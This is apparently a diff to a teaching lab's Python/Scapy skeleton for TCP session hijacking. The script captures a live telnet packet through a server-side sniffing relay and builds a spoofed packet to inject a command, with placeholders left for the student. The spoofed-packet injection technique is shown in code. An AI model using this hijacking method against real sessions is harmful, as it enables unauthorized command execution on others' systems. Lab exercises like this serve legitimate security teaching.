@@ -6,31 +6,41 @@ so the session stays alive and the injected command actually runs.
 Fill in every @@@@ yourself.
 """
 import socket
-from scapy.all import IP, TCP, sniff, raw
+from scapy.all import IP, TCP, raw
 
 TELNET_PORT = @@@@          # the telnet port you found with nmap
 
-# No iface= is passed to sniff(): this machine has a single network
-# interface, and hardcoding its name (e.g. "eth0") breaks as soon as the
-# real interface is named something else (ens4, enp0s3, ...), which is
-# exactly why captures were coming back empty. Scapy picks the right
-# interface itself from the routing table. If you ever need the name
-# directly, run `ip -brief link` and ignore `lo`.
+SERVER_IP  = "10.1.26.9"
+RELAY_PORT = 7879
+
+# remote_sniff(): this sandbox's network never delivers a copy of the
+# client<->server traffic to attacker (no port mirroring is configured
+# for this sandbox), so attacker can't sniff that connection directly no
+# matter which of its own interfaces it listens on. The server sees its
+# own traffic perfectly normally though, so it sniffs locally on our
+# behalf and sends the matching packet back to us over a plain UDP
+# request/response.
+def remote_sniff(port, timeout=30):
+    sock = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+    sock.settimeout(timeout)
+    sock.sendto(f"SNIFF:{port}".encode(), (SERVER_IP, RELAY_PORT))
+    data, _ = sock.recvfrom(65535)
+    if data == b"TIMEOUT":
+        raise RuntimeError(f"no packet seen on port {port} within {timeout}s - is there live traffic on it?")
+    return IP(data)
 
 # inject(): same reasoning as the RST attack skeleton. This sandbox's
 # virtual network silently drops any packet whose source isn't this
 # machine's own real address, so the final send has to happen on
 # whichever host you're impersonating (found straight from the packet's
-# own spoofed source field). A small relay already running there does
-# that for you - you still build the entire injected packet yourself.
-RELAY_PORT = 7879
-
+# own spoofed source field). The relay already running there does that
+# for you - you still build the entire injected packet yourself.
 def inject(pkt):
     relay_sock = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
     relay_sock.sendto(raw(pkt), (pkt[IP].src, RELAY_PORT))
 
-print(f"Sniffing one in-flight packet on port {TELNET_PORT}...")
-pkt = sniff(filter=f"tcp and port {TELNET_PORT}", count=1)[0]
+print(f"Asking the server to sniff one in-flight packet on port {TELNET_PORT}...")
+pkt = remote_sniff(TELNET_PORT)
 
 ip = IP(src=pkt[IP].src, dst=pkt[IP].dst)   # same direction as the client
 tcp = TCP(
